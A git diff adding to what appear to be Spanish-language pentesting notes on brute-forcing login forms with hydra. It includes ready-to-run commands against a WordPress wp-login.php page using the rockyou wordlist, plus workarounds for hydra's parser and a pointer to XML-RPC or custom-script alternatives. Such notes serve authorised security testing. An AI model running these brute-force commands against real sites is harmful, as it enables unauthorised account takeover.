@@ -52,3 +52,14 @@ hydra -L usuarios.txt -P /usr/share/wordlists/rockyou.txt <IP> http-post-form \
 
 - `-L` → archivo con usuarios (frente a `-l`, que es un solo usuario).
 - `-I` → no crea el fichero de resultados intermedios (evita reanudar por error una ejecución anterior).
+
+### Variante HTTPS + error con espacios (WordPress en español)
+
+Si la cadena de fallo contiene **espacios/acentos** (`Datos de acceso no válidos`), hydra da `optional parameters must have the format X=value`. Solución: usar el **redirect** como flag en vez del mensaje:
+
+```
+hydra -l <usuario> -P <wordlist> <dominio> https-post-form \
+  "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In&testcookie=1:Datos de acceso no válidos:F=Location" -s 443 -t 4
+```
+
+> Si hydra sigue fallando, usar XML-RPC (`Wpscan.md` §4) o script Python propio con `requests` — más control y sin dependencia del parser de hydra.
